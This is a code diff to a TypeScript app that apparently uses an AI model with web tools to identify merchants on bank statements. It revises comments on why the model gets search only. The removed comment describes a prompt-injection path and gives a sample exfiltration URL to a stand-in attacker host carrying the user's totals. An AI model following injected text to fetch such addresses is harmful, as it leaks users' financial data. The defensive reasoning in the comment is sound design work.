@@ -39,10 +39,10 @@ import type {
 /**
  * The node's own tools. Only the type is sent: the node supplies the rest.
  *
- * Search only, no page reads (`zs_web_read`). Text the model reads, in
- * statements and in search results, can tell it to read a page whose address
- * carries the user's data (`https://evil.example/?d=<their totals>`), and the
- * node would fetch that page before the app ever saw the address.
+ * Search only. The node also has a page read (`zs_web_read`), which it limits
+ * to addresses the user gave or a search returned, but this app's question is
+ * who is behind a statement line such as `SQ *…`, which search answers. A tool
+ * the model is not given is one that text it reads cannot talk it into using.
  */
 const WEB_TOOLS = [{ type: 'zs_web_search' }]
 
@@ -268,7 +268,7 @@ async function askOnce(
       // background. Cancelled, it would end without a verified receipt, so
       // the page could not settle it: the node would post its claim alone,
       // and the ticket would hold one of the account's slots until it
-      // lapses, which can be an hour (`slots.ts`). Read to its end, it costs
+      // lapses (`slots.ts`). Read to its end, it costs
       // the rest of its answer, bounded by the turn's output limit (usually a
       // fraction of a cent, never more than the ticket set aside), and
       // settles in seconds.
